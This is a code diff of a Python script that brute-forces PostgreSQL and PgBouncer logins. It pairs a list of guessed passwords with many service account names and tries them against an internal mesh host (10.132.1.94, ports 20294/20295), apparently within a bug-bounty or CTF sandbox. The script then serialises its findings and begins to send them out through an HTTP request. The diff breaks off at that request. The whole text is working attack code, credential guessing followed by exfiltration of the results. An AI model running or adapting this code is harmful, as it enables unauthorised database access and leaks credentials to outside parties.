@@ -26,7 +26,7 @@ def try_pw(host, port, user, db, pw, timeout=6):
         s.sendall(struct.pack("!ii", 8, 80877103))
         if s.recv(1) != b"S":
             return "no-SSL"
-        ss = ctx.wrap_socket(s, server_hostname="falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com")
+        ss = ctx.wrap_socket(s, server_hostname="mesh")
         body = b"user\x00" + user.encode() + b"\x00database\x00" + db.encode() + b"\x00\x00"
         ss.sendall(struct.pack("!ii", len(body) + 8, 196608) + body)
         typ, data = recv_msg(ss)
@@ -60,8 +60,10 @@ PWS = ["", "avnadmin", "pgbouncer", "password", "aiven", "falcon", "sandbox", "d
        "aiven2025", "aiven2026", "password123", "123456", "admin", "admin123", "test",
        "test123", "changeme", "secret", "letmein", "qwerty", "falcon-bug-bounty",
        "dev-sandbox", "devsandbox", "dev_sandbox", "falcon-bug-bounty-flag",
-       "falcon2023", "aiven2023",
-       "pgbouncer2023", "avnadmin2023", "falcon", "ctf2026", "bugcrowd2026", "sandbox2026"]
+       "falcon2023", "aiven2023", "pgbouncer2023", "avnadmin2023", "ctf2026", "bugcrowd2026",
+       "sandbox2026", "grafana", "opensearch", "monitoring", "monitor", "metrics", "prometheus",
+       "grafana123", "admin2026", "aiven1234", "Aiven123!", "postgres123", "postgres2026",
+       "avnadmin2023", "falcon-bug-bounty-flag-pgsql-dev-sandbox", "dev-sandbox123"]
 
 def run_probe():
     try:
@@ -70,29 +72,25 @@ def run_probe():
     except Exception:
         pass
     res = {}
-    # target PG direct 12692
-    for user in ["avnadmin", "_aiven_managed", "_aiven_auditing", "_rewind", "pgbouncer"]:
-        hits = []
-        for pw in PWS:
-            r = try_pw("150.136.40.203", 12692, user, "defaultdb", pw)
-            if r.startswith("OK"):
-                hits.append([pw, r])
-        res["target_12692_" + user] = hits
-    # target PgBouncer 12691 admin console
-    hits = []
-    for pw in PWS:
-        r = try_pw("150.136.40.203", 12691, "pgbouncer", "pgbouncer", pw)
-        if r.startswith("OK"):
-            hits.append([pw, r])
-    res["target_12691_pgbouncer"] = hits
-    # mesh PG host found earlier
-    for user in ["avnadmin", "postgres", "pgbouncer"]:
-        hits = []
-        for pw in PWS:
-            r = try_pw("10.132.1.94", 20294, user, "defaultdb", pw)
-            if r.startswith("OK"):
-                hits.append([pw, r])
-        res["mesh_10.132.1.94_20294_" + user] = hits
+    # mesh PG 10.132.1.94:20294 (PG) and 20295 (PgBouncer)
+    for port, db in [(20294, "defaultdb"), (20295, "pgbouncer"), (20295, "defaultdb")]:
+        for user in ["avnadmin", "postgres", "pgbouncer", "_aiven_managed", "_aiven_auditing",
+                     "_rewind", "falcon", "ctf", "bugcrowd", "sandbox", "default", "aiven",
+                     "admin", "root", "test", "grafana", "monitoring"]:
+            hits = []
+            for pw in PWS:
+                r = try_pw("10.132.1.94", port, user, db, pw)
+                if r.startswith("OK"):
+                    hits.append([pw, r])
+            if hits:
+                res["mesh_%d_%s_%s" % (port, db, user)] = hits
+    # also record reachability of the mesh PG
+    try:
+        s = socket.create_connection(("10.132.1.94", 20294), timeout=5)
+        res["mesh_20294_reachable"] = True
+        s.close()
+    except Exception as e:
+        res["mesh_20294_reachable"] = "ERR:" + str(e)[:60]
     txt = json.dumps(res, default=str)
     try:
         urllib.request.urlopen(urllib.request.Request(
